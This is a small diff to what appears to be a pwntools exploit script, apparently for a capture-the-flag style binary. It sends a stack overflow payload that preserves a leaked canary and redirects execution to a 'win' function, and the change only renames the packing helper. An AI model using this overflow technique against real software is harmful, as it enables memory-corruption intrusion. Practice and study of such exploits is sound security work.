@@ -52,7 +52,7 @@ def run() -> bool:
             io.close()
             continue
 
-        io.sendline(flat(b"A" * 256, p32(canary), b"BBBB", p32(win)))
+        io.sendline(flat_arch(b"A" * 256, p32(canary), b"BBBB", p32(win)))
         io.shutdown("send")
         out = io.recvall(timeout=6)
         io.close()
